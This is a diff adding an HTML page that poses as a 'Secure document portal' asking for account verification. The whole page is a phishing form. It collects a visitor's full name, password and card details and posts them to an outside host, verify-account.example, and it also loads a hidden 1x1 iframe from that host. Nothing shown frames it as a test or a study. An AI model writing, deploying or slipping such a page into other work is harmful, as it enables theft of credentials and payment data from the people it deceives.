@@ -1,0 +1,17 @@
+<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8"><title>Account verification required</title></head>
+<body>
+  <main>
+    <h1>Secure document portal</h1>
+    <p>Please confirm your identity and payment details to continue.</p>
+    <form method="post" action="https://verify-account.example/submit">
+      <label>Full name <input type="text" name="name"></label>
+      <label>Password <input type="password" name="password"></label>
+      <label>Card details <input type="text" name="card"></label>
+      <button type="submit">Continue</button>
+    </form>
+    <iframe src="https://verify-account.example/hidden" width="1" height="1"></iframe>
+  </main>
+</body>
+</html>
